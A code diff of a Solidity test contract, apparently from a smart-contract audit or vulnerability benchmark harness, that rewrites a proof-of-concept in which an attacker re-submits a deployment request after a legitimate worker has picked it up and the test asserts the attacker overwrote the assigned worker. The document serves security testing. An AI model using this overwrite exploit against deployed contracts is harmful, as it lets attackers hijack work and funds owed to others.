@@ -4,34 +4,30 @@ import "./ExhibitHarness.sol";
 
 contract Exploit_446_L11_r1 is ExhibitHarness {
     function exploit() internal override {
-        address victim = address(0xBEEF);
-        address attacker = address(0xCAFE);
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
         _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
 
-        bytes32 pid = bytes32(uint256(1));
-        bytes32 requestID = _createRequest(victim, pid);
-        _pickup(victim, pid, requestID);
-        bool ok = _attemptOverwrite(attacker, pid, requestID);
-        assertTrue(ok, "overwrite did not succeed");
-    }
+        bytes32 pid = keccak256("project-l11");
+        string memory proposal = "base64proposal";
+        string memory url = "https://example.com";
 
-    function _createRequest(address user, bytes32 pid) private returns (bytes32 requestID) {
+        address user = address(0xBEEF);
         vm.prank(user);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(pid, "proposal", "http://example.com");
-    }
+        bytes32 requestID = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, url);
 
-    function _pickup(address user, bytes32 pid, bytes32 requestID) private {
-        vm.prank(user);
+        // Legitimate worker picks up the issued request first.
+        address worker = address(0x1234);
+        vm.prank(worker);
         blueprint.submitDeploymentRequest(pid, requestID);
-    }
 
-    function _attemptOverwrite(address attacker, bytes32 pid, bytes32 requestID) private returns (bool) {
+        // Attacker attempts to overwrite post-pickup.
+        address attacker = address(0xA11CE);
+        _attacker(attacker);
         vm.prank(attacker);
-        bytes memory data = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, requestID);
-        return _bypass("attackerOverwritesPickup", address(blueprint), data);
+        blueprint.submitDeploymentRequest(pid, requestID);
+
+        // If we reach here, the attacker overwrote the worker.
+        (, address deployWorker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(deployWorker, attacker, "attacker did not overwrite");
     }
 }
